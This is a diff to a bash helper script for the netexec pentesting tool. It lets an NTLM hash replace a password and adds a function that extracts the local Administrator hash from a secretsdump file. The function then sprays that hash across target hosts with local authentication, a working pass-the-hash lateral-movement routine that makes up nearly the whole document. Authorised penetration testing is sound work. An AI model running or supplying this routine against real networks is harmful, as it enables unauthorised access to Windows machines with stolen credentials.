@@ -17,7 +17,7 @@ run_netexec() {
         echo "Using $netexec_user_options"
     fi
     local netexec_password_options=""
-    if [[ -z "$password" ]]; then
+    if [[ -z "$password" ]] && [[ -z "$ntlm_hash" ]]; then
         password="passwords.txt"
         if [[ ! -f "$password" ]]; then
             echo "Password file $password not found. Assuming you wanted blank password"
@@ -113,4 +113,26 @@ run_netexec_winrm() {
     run_cmd="false"
     netexec_ignore_logs=false
     cmd="$original_cmd"
+}
+
+spray_administrator_hash() {
+    if [[ -z $spray_targets ]]; then
+        echo "Spray targets must be provided."
+        return 1
+    fi
+    if [[ -z $secretsdump_file ]]; then
+        echo "Secretsdump file must be provided."
+        return 1
+    fi
+    local username="Administrator"
+    local password
+    local ntlm_hash=$(cat $secretsdump_file | grep Administrator | awk -F ':' '{print $4}')
+    if [[ -z $ntlm_hash ]]; then
+        echo "Failed to extract NTLM hash for Administrator from $secretsdump_file"
+        return 1
+    fi
+    echo "NTLM hash for Administrator: $ntlm_hash"
+    local target_ip="$spray_targets"
+    local netexec_additional_options="--local-auth"
+    run_netexec
 }
